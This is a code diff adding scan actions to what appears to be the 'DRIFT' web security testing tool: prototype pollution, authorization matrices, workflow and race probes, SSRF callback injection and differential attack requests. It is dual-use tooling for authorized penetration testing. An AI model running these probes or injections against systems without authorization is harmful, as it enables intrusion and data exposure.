+      const polluted = body.includes(`"${c}"`) || (json && JSON.stringify(json).includes(c)) || (res.status !== baseline.status && res.status === 500);
+      if (polluted) {
+        hit = true;
+        observations.push({ status: 'candidate', vulnClass: 'prototype_pollution', endpoint, method, confidence: 'low', summary: `Prototype-pollution-shaped payload "${payload}" changed response/status; verify with side-effect or reflection control.`, details: { payload, status: res.status, baselineStatus: baseline.status }, evidenceTrafficIds: [...rawEvidence(baseline), ...rawEvidence(res)] });
+        coverage.push({ endpoint, method, vulnClass: 'prototype_pollution', status: 'candidate', result: 'suspicious-response-change', evidenceTrafficIds: rawEvidence(res) });
+        break;
+      }
+    }
+    if (!hit) {
+      observations.push({ status: 'negative', vulnClass: 'prototype_pollution', endpoint, method, confidence: 'low', summary: 'No observable prototype pollution effect for harmless marker payloads.', details: { payloadsTested: payloads.length }, evidenceTrafficIds: rawEvidence(baseline) });
+      coverage.push({ endpoint, method, vulnClass: 'prototype_pollution', status: 'negative', result: 'no-effect', evidenceTrafficIds: rawEvidence(baseline) });
+    }
+  }
+  if (!observations.length) {
+    const vc = action === 'open_redirect' ? 'open_redirect' : action === 'host_header' ? 'host_header' : action;
+    observations.push({ status: 'negative', vulnClass: vc, endpoint, method, confidence: 'medium', summary: `No ${action.replace(/_/g, ' ')} indicator observed for the controlled payloads.`, details: { action }, evidenceTrafficIds: [], negativeControl: { controlledPayloads: true } });
+    coverage.push({ endpoint, method, vulnClass: vc, status: 'negative', result: 'no-indicator', evidenceTrafficIds: [] });
+  }
+  const cands = observations.filter((o) => o.status === 'candidate');
+  return { ok: true, action, observations, coverage, data: { url, candidates: cands.length, results: observations.map((o) => ({ status: o.status, vulnClass: o.vulnClass, confidence: o.confidence, summary: o.summary, evidenceTrafficIds: o.evidenceTrafficIds })) }, text: `${action} on ${url}: ${cands.length} candidate(s), ${observations.length - cands.length} negative.` };
+}
+
+async function authzMatrix(args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const baseUrl = String(args.url ?? '').trim();
+  if (!baseUrl) throw new Error('url is required for authz_matrix');
+  const identities = Array.isArray(args.identities) ? (args.identities as Array<Record<string, unknown>>) : [{ name: 'anonymous' }];
+  const endpoints = Array.isArray(args.endpoints) ? (args.endpoints as Array<Record<string, unknown>>) : [{ method: 'GET', path: '' }];
+  const restricted = new Set((Array.isArray(args.expect_denied_for) ? (args.expect_denied_for as unknown[]) : []).map(String));
+  const baselineIdentity = String(args.baseline_identity ?? identities[0]?.name ?? 'anonymous');
+  const observations: TestObservation[] = [];
+  const coverage: NonNullable<TestActionOutput['coverage']> = [];
+  const matrix: Array<Record<string, unknown>> = [];
+  const cellByEndpoint = new Map<string, Array<{ identity: string; res: HttpToolResult; summary: Record<string, unknown> }>>();
+  for (const ep of endpoints.slice(0, 25)) {
+    const method = String(ep.method ?? args.method ?? 'GET').toUpperCase();
+    const path = String(ep.path ?? ep.url ?? '');
+    let endpointUrl: string;
+    try { endpointUrl = new URL(path, baseUrl).toString(); } catch { endpointUrl = baseUrl; }
+    const epPath = pathOf(endpointUrl);
+    const cells: Array<{ identity: string; res: HttpToolResult; summary: Record<string, unknown> }> = [];
+    for (const ident of identities.slice(0, 8)) {
+      const name = String(ident.name ?? 'identity');
+      const headers: Record<string, string> = { ...((args.headers as Record<string, string>) ?? {}), ...((ep.headers as Record<string, string>) ?? {}), ...((ident.headers as Record<string, string>) ?? {}) };
+      const body = (ep.body ?? args.body ?? ident.body) as string | undefined;
+      const res = await send(ctx, { method, url: endpointUrl, headers, body, session: ident.session ? String(ident.session) : undefined, follow_redirects: false });
+      const sum = responseSummary(res);
+      cells.push({ identity: name, res, summary: sum });
+      matrix.push({ endpoint: epPath, method, identity: name, status: sum.status, bytes: sum.bytes, bodyHash: sum.bodyHash, title: sum.title, jsonKeys: sum.jsonKeys, contentType: sum.contentType, trafficId: sum.trafficId });
+    }
+    cellByEndpoint.set(`${method} ${epPath}`, cells);
+    const baseline = cells.find((c) => c.identity === baselineIdentity) ?? cells[0]!;
+    const baselineBody = baseline.res.body ?? '';
+    const sensitiveKeyRe = /"(?:email|phone|address|ssn|dob|name|username|balance|token|secret|role|admin|owner|account|card|iban|salary|internal|private)/i;
+    for (const cell of cells) {
+      if (cell.identity === baseline.identity) continue;
+      const c = cell;
+      const sum = c.summary as Record<string, unknown>;
+      const baselineSum = baseline.summary as Record<string, unknown>;
+      if (sum.error || !sum.status) {
+        coverage.push({ endpoint: epPath, method, vulnClass: 'authz', identity: c.identity, status: 'blocked', result: String(sum.error ?? 'no response'), evidenceTrafficIds: rawEvidence(c.res) });
+        continue;
+      }
+      const sameData = sum.status === baselineSum.status && sum.status === 200 && sum.normalizedBodyHash === baselineSum.normalizedBodyHash && Number(sum.bytes) > 2;
+      const hasSensitive = c.res.body ? sensitiveKeyRe.test(c.res.body.slice(0, 20_000)) : false;
+      const shouldBeDenied = restricted.has(c.identity);
+      const bodyChanged = sum.status !== baselineSum.status || sum.normalizedBodyHash !== baselineSum.normalizedBodyHash;
+      let candidate = false;
+      let summaryText = '';
+      if (shouldBeDenied && sameData && Number(sum.bytes) > 20) {
+        candidate = true;
+        summaryText = `Authorization boundary anomaly (${baseline.identity} vs ${c.identity}): restricted identity ${c.identity} received HTTP 200 with the same data (${sum.bytes} bytes) as baseline, not just a status-code difference.`;
+      } else if (shouldBeDenied && sum.status === 200 && hasSensitive && bodyChanged && Number(sum.bytes) > 50) {
+        candidate = true;
+        summaryText = `Authorization boundary anomaly (${baseline.identity} vs ${c.identity}): restricted identity ${c.identity} received HTTP 200 with sensitive-looking JSON fields (${sum.bytes} bytes).`;
+      } else if (shouldBeDenied && sum.status === 200 && hasSensitive) {
+        candidate = true;
+        summaryText = `Authorization boundary anomaly (${baseline.identity} vs ${c.identity}): restricted identity ${c.identity} received HTTP 200 with sensitive data fields.`;
+      }
+      const obs: TestObservation = candidate ? {
+        status: 'candidate', vulnClass: 'authz', endpoint: epPath, method, identity: c.identity, confidence: (sameData || (baseline.res.body ?? '').length > 0) ? 'high' : 'medium',
+        summary: summaryText,
+        details: {
+          baselineIdentity: baseline.identity, testedIdentity: c.identity,
+          baseline: { status: baselineSum.status, bytes: baselineSum.bytes, bodyHash: baselineSum.bodyHash, jsonKeys: baselineSum.jsonKeys, trafficId: baselineSum.trafficId },
+          tested: { status: sum.status, bytes: sum.bytes, bodyHash: sum.bodyHash, jsonKeys: sum.jsonKeys, trafficId: sum.trafficId },
+          comparison: { sameBody: sameData, hasSensitiveFields: hasSensitive, statusEqual: sum.status === baselineSum.status, bytesDelta: Number(sum.bytes) - Number(baselineSum.bytes) },
+        },
+        evidenceTrafficIds: [...rawEvidence(baseline.res), ...rawEvidence(c.res)],
+        negativeControl: { baselineStatus: baselineSum.status, baselineBytes: baselineSum.bytes, testedStatus: sum.status, testedBytes: sum.bytes, responseCompared: true },
+      } : {
+        status: 'negative', vulnClass: 'authz', endpoint: epPath, method, identity: c.identity, confidence: 'medium',
+        summary: shouldBeDenied ? `Restricted identity ${c.identity} did not receive baseline-equivalent accessible data (HTTP ${sum.status}, ${sum.bytes} bytes).` : `Compared ${c.identity} against ${baseline.identity}: HTTP ${sum.status}, ${sum.bytes} bytes.`,
+        details: { baselineIdentity: baseline.identity, comparison: { sameBody: sameData, hasSensitiveFields: hasSensitive, statusEqual: sum.status === baselineSum.status } },
+        evidenceTrafficIds: [...rawEvidence(baseline.res), ...rawEvidence(c.res)],
+        negativeControl: { baselineStatus: baselineSum.status, testedStatus: sum.status },
+      };
+      observations.push(obs);
+      coverage.push({ endpoint: epPath, method, vulnClass: 'authz', identity: c.identity, status: candidate ? 'candidate' : 'negative', result: candidate ? 'cross-identity-access' : `http-${sum.status}`, notes: truncText(summaryText || obs.summary, 300), evidenceTrafficIds: rawEvidence(c.res) });
+    }
+  }
+  const cands = observations.filter((o) => o.status === 'candidate');
+  return {
+    ok: true, action: 'authz_matrix', observations, coverage,
+    data: { baseUrl, baselineIdentity, matrix, anomalies: cands, results: observations.map((o) => ({ status: o.status, endpoint: o.endpoint, method: o.method, identity: o.identity, confidence: o.confidence, summary: o.summary, evidenceTrafficIds: o.evidenceTrafficIds })) },
+    text: `Authorization matrix tested ${endpoints.length} endpoint(s) × ${identities.length} identity/identities: ${cands.length} anomaly candidate(s). Comparisons use status, response size, normalized body hash, JSON keys and sensitive-field presence — never status codes alone.`,
+  };
+}
+
+function truncText(s: string, max: number): string { return s.length > max ? s.slice(0, max - 1) + '…' : s; }
+
+async function workflowRun(args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const steps = Array.isArray(args.steps) ? (args.steps as Array<Record<string, unknown>>) : [];
+  if (!steps.length) throw new Error('steps array is required for workflow');
+  if (steps.length > 20) throw new Error('workflow is limited to 20 steps');
+  const vars: Record<string, unknown> = { ...((args.variables as Record<string, unknown>) ?? {}) };
+  const results: Array<Record<string, unknown>> = [];
+  const observations: TestObservation[] = [];
+  const coverage: NonNullable<TestActionOutput['coverage']> = [];
+  let failedStep = false;
+  for (let i = 0; i < steps.length; i++) {
+    const rawStep = steps[i]!;
+    const step = interpolate(rawStep, vars) as Record<string, unknown>;
+    const name = String(step.name ?? `step-${i + 1}`);
+    const method = String(step.method ?? 'GET').toUpperCase();
+    let url = String(step.url ?? '');
+    if (!url) throw new Error(`step "${name}" requires url`);
+    if (!/^https?:\/\//i.test(url)) { try { url = new URL(url, String(args.base_url ?? args.url ?? '')).toString(); } catch { /* scope check will reject invalid URL */ } }
+    const res = await send(ctx, { method, url, headers: step.headers as Record<string, string> | undefined, body: step.body !== undefined ? (typeof step.body === 'string' ? step.body : JSON.stringify(step.body)) : undefined, session: step.session as string | undefined, follow_redirects: step.follow_redirects !== false });
+    const sum = responseSummary(res);
+    const extracted: Record<string, unknown> = {};
+    if (step.extract && typeof step.extract === 'object') {
+      for (const [k, spec] of Object.entries(step.extract as Record<string, string>)) {
+        const val = extractValue(res, String(spec));
+        vars[k] = val;
+        vars[`${name}.${k}`] = val;
+        extracted[k] = val;
+      }
+    }
+    const expectedStatus = step.expect_status !== undefined ? (Array.isArray(step.expect_status) ? step.expect_status.map(Number) : [Number(step.expect_status)]) : null;
+    const expectationMet = !expectedStatus || expectedStatus.includes(Number(res.status));
+    results.push({ step: i + 1, name, method, url: redactUrl(url), status: res.status ?? null, expectationMet, expectedStatus, bytes: sum.bytes, jsonKeys: sum.jsonKeys, extracted, trafficId: res.traffic_id });
+    coverage.push({ endpoint: pathOf(url), method, vulnClass: String(step.vuln_class ?? args.vuln_class ?? 'business_logic'), identity: String(step.session ?? args.session ?? 'default'), status: expectationMet ? 'tested' : 'candidate', result: expectationMet ? `http-${res.status}` : `unexpected-http-${res.status}`, notes: name, evidenceTrafficIds: rawEvidence(res) });
+    if (!expectationMet) {
+      failedStep = true;
+      if (step.expectation_failure_is_finding !== false) {
+        observations.push({ status: 'candidate', vulnClass: 'business_logic', endpoint: pathOf(url), method, confidence: 'medium', summary: `Workflow step "${name}" returned HTTP ${res.status}; expected ${expectedStatus?.join('/')}. Verify whether this is a security-relevant state transition or parameter tampering issue.`, details: { step: name, stepIndex: i + 1, expectedStatus, observed: sum, extracted, previousSteps: results.slice(0, -1) }, evidenceTrafficIds: rawEvidence(res) });
+      }
+    }
+    if (step.stop_if_status !== undefined && Number(res.status) === Number(step.stop_if_status)) break;
+  }
+  if (!observations.length) {
+    for (const cov of coverage) {
+      if (cov.status === 'tested') { cov.status = 'negative'; cov.result = `control-passed:${cov.result}`; }
+    }
+    const last = results[results.length - 1];
+    const evidenceTrafficIds = results.map((r) => String(r.trafficId ?? '')).filter(Boolean);
+    observations.push({
+      status: 'negative', vulnClass: String(args.vuln_class ?? 'business_logic'), endpoint: pathOf(String(last?.url ?? args.base_url ?? args.url ?? '/')),
+      method: String(last?.method ?? 'GET'), confidence: 'medium',
+      summary: `Workflow executed ${results.length} step(s) and all explicit status expectations were met; no workflow/state anomaly observed under this control flow.`,
+      details: { stepsExecuted: results.length, expectationsMet: results.every((r) => r.expectationMet === true), results }, evidenceTrafficIds, negativeControl: { explicitExpectationsMet: true },
+    });
+  }
+  return { ok: true, action: 'workflow', observations, coverage, data: { stepsExecuted: results.length, failedStep, variables: vars, results }, text: `Workflow executed ${results.length}/${steps.length} step(s): ${failedStep ? 'at least one expectation failed (see observations)' : 'all explicit expectations met'}.` };
+}
+
+async function raceTest(args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const count = Math.min(10, Math.max(2, Number(args.count ?? 5) || 5));
+  const request = (args.request && typeof args.request === 'object' ? args.request : args) as Record<string, unknown>;
+  const method = String(request.method ?? 'POST').toUpperCase();
+  const url = String(request.url ?? '').trim();
+  if (!url) throw new Error('url is required for race');
+  const headers = request.headers as Record<string, string> | undefined;
+  const body = request.body !== undefined ? (typeof request.body === 'string' ? request.body : JSON.stringify(request.body)) : undefined;
+  const session = request.session ? String(request.session) : undefined;
+  const results = await Promise.all(Array.from({ length: count }, () => send(ctx, { method, url, headers, body, session, follow_redirects: false })));
+  const summaries = results.map((r) => responseSummary(r));
+  const byStatus: Record<string, number> = {};
+  for (const s of summaries) byStatus[String(s.status)] = (byStatus[String(s.status)] ?? 0) + 1;
+  const distinctHashes = new Set(summaries.map((s) => s.bodyHash)).size;
+  const successCount = summaries.filter((s) => Number(s.status) >= 200 && Number(s.status) < 300).length;
+  const expectedSuccess = Math.min(count, Math.max(0, Number(args.expected_success ?? 1)));
+  const candidate = successCount > expectedSuccess && distinctHashes > 1;
+  const endpoint = pathOf(url);
+  const obs: TestObservation = candidate ? {
+    status: 'candidate', vulnClass: 'race_condition', endpoint, method, confidence: 'medium',
+    summary: `Concurrent requests (${count}) produced ${successCount} successful responses (expected ≤${expectedSuccess}) with ${distinctHashes} distinct response bodies — possible race condition / limit bypass. Verify domain effect (e.g., duplicate redemption, balance, duplicate record).`,
+    details: { count, expectedSuccess, byStatus, distinctBodyHashes: distinctHashes, statuses: summaries.map((s) => ({ status: s.status, bytes: s.bytes, bodyHash: s.bodyHash, trafficId: s.trafficId })) },
+    evidenceTrafficIds: results.flatMap(rawEvidence),
+    negativeControl: { expectedSuccess, successCount },
+  } : {
+    status: 'negative', vulnClass: 'race_condition', endpoint, method, confidence: 'low',
+    summary: `Concurrent burst (${count}) observed ${successCount} 2xx response(s), expected ≤${expectedSuccess}; no distinct-success anomaly seen at response level.`, details: { count, expectedSuccess, byStatus, distinctBodyHashes: distinctHashes }, evidenceTrafficIds: results.flatMap(rawEvidence), negativeControl: { expectedSuccess, successCount },
+  };
+  return { ok: true, action: 'race', observations: [obs], coverage: [{ endpoint, method, vulnClass: 'race_condition', status: candidate ? 'candidate' : 'negative', result: `${successCount} successes / ${distinctHashes} bodies`, evidenceTrafficIds: results.flatMap(rawEvidence) }], data: { url, count, expectedSuccess, successCount, byStatus, distinctBodyHashes: distinctHashes, results: summaries.map((s) => ({ status: s.status, bytes: s.bytes, bodyHash: s.bodyHash, trafficId: s.trafficId })) }, text: `Race probe (${count} concurrent ${method} ${redactUrl(url)}): ${successCount} 2xx responses, ${distinctHashes} distinct body hashes — ${candidate ? 'candidate anomaly' : 'no anomaly'}.` };
+}
+
+async function ssrfProbe(url: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const param = String(args.parameter ?? '').trim();
+  if (!param) throw new Error('parameter is required for ssrf_probe');
+  const location = String(args.location ?? 'query');
+  const method = String(args.method ?? 'GET').toUpperCase();
+  const base: HttpToolParams = { method, url, body: args.body as string | undefined, headers: args.headers as Record<string, string> | undefined, session: args.session as string | undefined, follow_redirects: false };
+  const c = canary('ssrf');
+  let listenHost = '127.0.0.1';
+  let listenPort = 0;
+  const hits: Array<{ path: string; method: string; ua: string; ts: string }> = [];
+  const targetIsLocal = (() => { try { const h = new URL(url).hostname; return ['127.0.0.1', 'localhost', '::1'].includes(h); } catch { return false; } })();
+  if (args.callback_url) {
+    // Explicit callback URL (e.g. authorized OAST collaborator) is injected as-is.
+    const callback = String(args.callback_url);
+    const res = await send(ctx, mutateRequest(base, param, location, callback));
+    const sum = responseSummary(res);
+    return { ok: true, action: 'ssrf_probe', observations: [{ status: 'inconclusive', vulnClass: 'ssrf', endpoint: pathOf(url), method, parameter: param, confidence: 'low', summary: 'Callback URL injected; inspect your authorized callback/OAST receiver for interactions to confirm blind SSRF.', details: { callback, attackStatus: sum.status, bytes: sum.bytes }, evidenceTrafficIds: rawEvidence(res) }], coverage: [{ endpoint: pathOf(url), method, vulnClass: 'ssrf', status: 'tested', result: 'callback-injected', notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(res) }], data: { callback, results: [sum] }, text: 'SSRF callback payload sent. Check the authorized callback receiver for inbound interaction; response alone is inconclusive.' };
+  }
+  const server = http.createServer((req, res) => {
+    hits.push({ path: req.url ?? '/', method: req.method ?? 'GET', ua: String(req.headers['user-agent'] ?? ''), ts: new Date().toISOString() });
+    res.writeHead(200, { 'content-type': 'text/plain' }); res.end('drift-ssrf-callback');
+  });
+  if (targetIsLocal) {
+    await new Promise<void>((resolve) => server.listen(0, listenHost, () => resolve()));
+    listenPort = (server.address() as { port: number }).port;
+  }
+  const callbackUrl = listenPort ? `http://${listenHost}:${listenPort}/${c}` : `https://${c}.drift-oast.invalid/`;
+  let res: HttpToolResult;
+  try {
+    res = await send(ctx, mutateRequest(base, param, location, callbackUrl));
+    if (listenPort) await new Promise((r) => setTimeout(r, 900));
+  } finally {
+    await new Promise<void>((resolve) => server.close(() => resolve()));
+  }
+  const hit = hits.length > 0;
+  const sum = responseSummary(res);
+  const obs: TestObservation = hit ? {
+    status: 'candidate', vulnClass: 'ssrf', endpoint: pathOf(url), method, parameter: param, confidence: 'high',
+    summary: `SSRF confirmed: injected URL ${callbackUrl} caused the target to connect back to the DRIFT loopback listener (${hits.length} interaction(s)) — concrete server-side request forgery proof with a harmless callback.`,
+    details: { callbackUrl, hits, attackStatus: sum.status, attackBytes: sum.bytes },
+    evidenceTrafficIds: rawEvidence(res),
+    negativeControl: { callbackHitWithoutInjection: false, callbackUrl },
+  } : {
+    status: 'negative', vulnClass: 'ssrf', endpoint: pathOf(url), method, parameter: param, confidence: 'low',
+    summary: listenPort ? `No callback interaction observed on the DRIFT loopback listener after injecting ${callbackUrl}; in-band response was HTTP ${sum.status}. Blind SSRF via other protocols/out-of-band channels is not ruled out.` : 'Target is remote; loopback callback cannot reach this DRIFT instance. Provide callback_url (authorized OAST endpoint) for blind SSRF confirmation or test in-band response differences.',
+    details: { callbackUrl, hits, attackStatus: sum.status, attackBytes: sum.bytes, targetIsLocal }, evidenceTrafficIds: rawEvidence(res), negativeControl: { callbackHits: 0 },
+  };
+  return { ok: true, action: 'ssrf_probe', observations: [obs], coverage: [{ endpoint: pathOf(url), method, vulnClass: 'ssrf', status: hit ? 'candidate' : 'negative', result: hit ? 'callback-hit' : 'no-callback', notes: `parameter=${param}`, evidenceTrafficIds: rawEvidence(res) }], data: { callbackUrl, hits, attackSummary: sum }, text: hit ? `SSRF candidate: callback listener received ${hits.length} request(s) from target after injecting ${callbackUrl}.` : `SSRF probe for parameter "${param}": no loopback callback observed (HTTP ${sum.status}).` };
+}
+
+async function diffAction(args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const url = String(args.url ?? '').trim();
+  if (!url) throw new Error('url is required for diff');
+  const method = String(args.method ?? 'GET').toUpperCase();
+  const base: HttpToolParams = { method, url, body: args.body as string | undefined, headers: args.headers as Record<string, string> | undefined, session: args.session as string | undefined, follow_redirects: false };
+  let baselineReq = base; let attackReq = base;
+  if (args.parameter) {
+    const loc = String(args.location ?? 'query');
+    const bv = String(args.baseline_value ?? `driftBaseline${canary('b')}`);
+    const av = String(args.attack_value ?? '');
+    if (!av) throw new Error('attack_value is required when parameter is provided');
+    baselineReq = mutateRequest(base, String(args.parameter), loc, bv);
+    attackReq = mutateRequest(base, String(args.parameter), loc, av);
+  } else {
+    if (args.baseline_url || args.baseline_body || args.baseline_headers) baselineReq = { method: String(args.baseline_method ?? method).toUpperCase(), url: String(args.baseline_url ?? url), body: (args.baseline_body ?? args.body) as string | undefined, headers: (args.baseline_headers ?? args.headers) as Record<string, string> | undefined, session: args.baseline_session ? String(args.baseline_session) : (args.session as string | undefined), follow_redirects: false };
+    if (args.attack_url || args.attack_body || args.attack_headers) attackReq = { method: String(args.attack_method ?? method).toUpperCase(), url: String(args.attack_url ?? url), body: (args.attack_body ?? args.body) as string | undefined, headers: (args.attack_headers ?? args.headers) as Record<string, string> | undefined, session: args.attack_session ? String(args.attack_session) : (args.session as string | undefined), follow_redirects: false };
+  }
+  const bRes = await send(ctx, baselineReq);
+  const aRes = await send(ctx, attackReq);
+  // Optional reproduction count to measure stability / noise.
+  const repeats = Math.min(5, Math.max(0, Number(args.repeats ?? 0) || 0));
+  const repeatHashes: string[] = [];
+  for (let i = 0; i < repeats; i++) repeatHashes.push(String(responseSummary(await send(ctx, baselineReq)).bodyHash));
+  const b = responseSummary(bRes); const a = responseSummary(aRes);
+  const differences: Record<string, unknown> = {};
+  for (const key of ['status', 'bytes', 'contentType', 'title', 'bodyHash', 'normalizedBodyHash', 'location', 'jsonKeys']) {
+    if (JSON.stringify(b[key]) !== JSON.stringify(a[key])) differences[key] = { baseline: b[key], attack: a[key] };
+  }
+  const stableBaseline = repeatHashes.length ? repeatHashes.every((h) => h === b.bodyHash) : true;
+  const meaningful = Boolean(differences.status || differences.bodyHash || differences.bytes || differences.location);
+  const endpoint = pathOf(bRes.final_url ?? url);
+  const obs: TestObservation = {
+    status: meaningful ? 'candidate' : 'negative', vulnClass: String(args.vuln_class ?? 'differential'), endpoint, method, parameter: args.parameter ? String(args.parameter) : undefined,
+    confidence: meaningful && stableBaseline ? 'medium' : meaningful ? 'low' : 'medium',
+    summary: meaningful ? `Differential response detected (${Object.keys(differences).join(', ')}) between control and attack requests${args.parameter ? ` for parameter "${String(args.parameter)}"` : ''}.${stableBaseline ? '' : ' Control response was not perfectly stable across repeats; treat as low confidence.'}` : 'No meaningful response difference between baseline and attack request.',
+    details: { baseline: b, attack: a, differences, stableBaseline, repeatHashes, baselineRequest: redactReq(baselineReq), attackRequest: redactReq(attackReq) },
+    evidenceTrafficIds: [...rawEvidence(bRes), ...rawEvidence(aRes)],
+    negativeControl: { baseline: b, repeats, stableBaseline },
+  };
+  return { ok: true, action: 'diff', observations: [obs], coverage: [{ endpoint, method, vulnClass: String(args.vuln_class ?? 'differential'), identity: String(args.attack_session ?? args.session ?? 'default'), status: meaningful ? 'candidate' : 'negative', result: meaningful ? Object.keys(differences).join(',') : 'no-difference', notes: args.parameter ? `parameter=${String(args.parameter)}` : undefined, evidenceTrafficIds: [...rawEvidence(bRes), ...rawEvidence(aRes)] }], data: { baseline: b, attack: a, differences, stableBaseline, repeats }, text: obs.summary };
+}
+
+function redactReq(req: HttpToolParams): Record<string, unknown> {
+  return { method: req.method ?? 'GET', url: redactUrl(req.url), headers: req.headers ? Object.fromEntries(Object.entries(req.headers).map(([k, v]) => [/authorization|cookie|api-key|token|secret/i.test(k) ? k : k, /authorization|cookie|api-key|token|secret/i.test(k) ? '[REDACTED]' : v])) : undefined, bodyPreview: req.body ? String(req.body).slice(0, 300) : undefined };
+}
+
+export async function runHuntingAction(action: string, args: Record<string, unknown>, ctx: HttpToolContext): Promise<TestActionOutput> {
+  const url = String(args.url ?? '').trim();
+  if (['diff'].includes(action)) return diffAction(args, ctx);
+  if (['xss_scan'].includes(action)) { if (!url) throw new Error('url is required'); return xssScan(url, args, ctx); }
+  if (['sqli_scan', 'nosqli_scan', 'ssti_scan', 'command_injection', 'path_traversal'].includes(action)) { if (!url) throw new Error('url is required'); return injectionScan(action, url, args, ctx); }
+  if (['open_redirect', 'cors', 'host_header', 'cache_probe', 'hpp', 'prototype_pollution'].includes(action)) { if (!url) throw new Error('url is required'); return genericScan(action, url, args, ctx); }
+  if (action === 'ssrf_probe') { if (!url) throw new Error('url is required'); return ssrfProbe(url, args, ctx); }
+  if (action === 'authz_matrix') return authzMatrix(args, ctx);
+  if (action === 'workflow') return workflowRun(args, ctx);
+  if (action === 'race') return raceTest(args, ctx);
+  throw new Error(`Unknown test action "${action}". Supported: diff, xss_scan, sqli_scan, nosqli_scan, ssti_scan, command_injection, path_traversal, open_redirect, cors, host_header, cache_probe, hpp, prototype_pollution, ssrf_probe, authz_matrix, workflow, race.`);
+}
